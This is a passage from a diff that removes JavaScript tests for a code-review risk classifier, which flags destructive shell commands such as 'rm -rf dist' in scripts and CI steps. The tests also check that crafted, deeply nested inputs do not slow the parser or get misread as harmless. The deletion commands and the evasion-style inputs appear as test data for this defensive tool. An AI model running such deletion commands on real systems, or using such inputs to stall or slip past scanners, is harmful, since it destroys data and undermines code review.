-    'rm -rf "$tmp"', 'rm -rf $TMP_DIR', 'rm -rf -- "$buildTmp"', 'rm -rf "${TMPDIR:?}"', 'rm -rf "${tmp:?not set}" # it\'s done', 'rm -rf "$tmp" "$tmp2"',
-    'rm -rf "$tmp" 2>/dev/null', 'rm -rf "$tmp" 2>>"${LOG_FILE}"', 'rm -rf "$tmp" >> "${LOG_DIR}/clean.log" 2>&1', 'rm -rf "$tmp" >>${LOG} 2>&1', 'rm -rf "$tmp" >"a b" </dev/null',
-    'rm -rf "$tmp" >|"$log"', 'case $1 in clean) rm -rf "$tmp";; esac', 'trap \'rm -rf "$tmp" 2>/dev/null\' EXIT', 'work="$(mktemp -d)"\ntrap \'rm -rf "$work"\' EXIT', 'clean() {\n  local work=$(mktemp -d)\n  rm -rf "$work"\n}',
-    'rm -f dist/a.js', 'git rm -rf dist', 'echo "rm -rf dist"', '# rm -rf dist', 'cat <<EOF\nrm -rf dist\nEOF',
-  ]) assert.deepEqual(removalReasons(script), [[], [], []], script);
-  assert.deepEqual(removalReasons('if x; then\n  rm -rf dist\nfi', 'rm -rf dist'), [[], [], []]);
-  assert.deepEqual(removalReasons('ls', 'rm -rf dist\nls'), [[], [], []]);
-});
-
-test('#471: the head decides when a hunk starts inside a quoted text', () => {
-  const script = last => `#!/bin/sh\ncat <<EOF\none\ntwo\nthree\nfour\n${last}\nEOF`;
-  assert.deepEqual(changedFile('scripts/help.sh', script('five'), script('rm -rf dist')).withHead, []);
-});
-
-test('#471: more text than the reading limit, or a bracket that never closes, is never read as harmless', () => {
-  const started = performance.now();
-  const long = Array.from({ length: 20000 }, (_, i) => `echo ${i}`);
-  const script = riskTier(file('scripts/clean.sh', { add: ['rm -rf "$tmp"', ...long] }));
-  assert.equal(script.tier, 2);
-  const ci = above => weakenedIn(stepOf(above, ['npm ci', 'npm test', ...long]), stepOf(above, ['npm ci', 'npm test -- --all', ...long]));
-  assert.deepEqual(ci(['    runs-on: ubuntu-latest']), [STEP_REMOVED]);
-  assert.deepEqual(changedFile('scripts/clean.sh', '#!/bin/sh\nls', '#!/bin/sh\nls "$(ls"\nrm -rf "$tmp"').withHead, [REMOVAL]);
-  const many = riskTier(Array.from({ length: 200 }, (_, i) => file(`s/${i}.sh`, { add: [`rm -rf "$tmp"; ${'<(|()'.repeat(19000)}`] })).join('\n'));
-  assert.equal(many.tier, 2);
-  assert.ok(performance.now() - started < 20000);
-});
-
-test('#471: a crafted line under the reading limit costs seconds at most and is never read as harmless', () => {
-  for (const unit of ['$(', '"$(', '((', '${', '<(', "$(')'", '`', '"', ' ', '! ', '<<E ', '>', '>(a)', '};&', '${{', '$(${', '${((', '((${', '<(|()', '&=(()', ' ${}', 'x=${a} ', '<<E; run: |${$(case x in "> ]]; ']) {
-    const line = unit.repeat(Math.ceil(90000 / unit.length));
-    const started = performance.now();
-    const ci = riskTier(file(CI, { del: [`          npm test ${line}x`], add: ['          ls'] }));
-    const sh = riskTier(file('scripts/clean.sh', { add: [`rm -rf dist; ${line}x`] }));
-    assert.ok(performance.now() - started < 10000, unit);
-    assert.deepEqual([ci.reasons.includes(STEP_REMOVED), sh.tier], [true, 2], unit);
   }
 });
 
